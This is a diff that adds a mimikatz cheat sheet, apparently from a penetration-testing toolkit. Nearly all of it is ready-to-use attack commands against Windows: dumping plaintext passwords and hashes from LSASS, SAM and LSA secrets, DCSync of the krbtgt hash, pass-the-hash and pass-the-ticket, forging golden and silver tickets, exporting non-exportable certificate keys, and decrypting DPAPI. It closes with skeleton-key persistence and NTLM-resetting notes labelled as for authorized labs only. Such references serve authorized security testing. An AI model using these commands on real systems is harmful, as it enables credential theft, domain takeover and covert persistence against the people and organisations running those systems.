@@ -1,0 +1,56 @@
+% mimikatz
+@ vars-common
+
+; Runs ON a Windows target (needs local admin for most). Not on this box —
+; transfer mimikatz.exe (github.com/gentilkiwi/mimikatz) or use the pypykatz /
+; impacket equivalents from Linux (see tools/impacket.cheat, ad/ad-credentials).
+; Linux-side mimikatz.py exists in impacket but is limited; prefer nxc/secretsdump.
+
+; ---- Always start with ----
+
+# enable SeDebug + elevate to SYSTEM token
+mimikatz # privilege::debug
+mimikatz # token::elevate
+
+; ---- Credential dumping ----
+
+# plaintext/NTLM from LSASS (classic)
+mimikatz # sekurlsa::logonpasswords
+
+# all Kerberos tickets in memory
+mimikatz # sekurlsa::tickets /export
+
+# local account hashes from SAM
+mimikatz # lsadump::sam
+
+# LSA secrets / cached domain creds
+mimikatz # lsadump::lsa /patch
+
+# DCSync a user's hash from a DC (needs replication rights)
+mimikatz # lsadump::dcsync /domain:<domain> /user:<domain>\krbtgt
+
+; ---- Pass / overpass / tickets ----
+
+# pass-the-hash: spawn a process as user with their NTLM
+mimikatz # sekurlsa::pth /user:<user> /domain:<domain> /ntlm:<hash> /run:cmd.exe
+
+# pass-the-ticket: load a .kirbi into the session
+mimikatz # kerberos::ptt <ticket.kirbi>
+
+# golden ticket (krbtgt hash/aes -> any user)
+mimikatz # kerberos::golden /user:Administrator /domain:<domain> /sid:<domain_sid> /krbtgt:<krbtgt_hash> /ptt
+
+# silver ticket (service account hash -> one service)
+mimikatz # kerberos::golden /user:Administrator /domain:<domain> /sid:<domain_sid> /target:<host_fqdn> /service:cifs /rc4:<service_hash> /ptt
+
+; ---- DPAPI / certificates ----
+
+# export machine/user certificates (incl. non-exportable keys)
+mimikatz # crypto::certificates /systemstore:local_machine /export
+
+# decrypt DPAPI masterkey / blobs
+mimikatz # dpapi::masterkey /in:<masterkey_file> /sid:<sid>
+
+; ---- Persistence (lab/authorized only; reference) ----
+; misc::skeleton  (patch LSASS on DC, password 'mimikatz' for all)  — very noisy
+; lsadump::setntlm / changentlm — set a user's NTLM
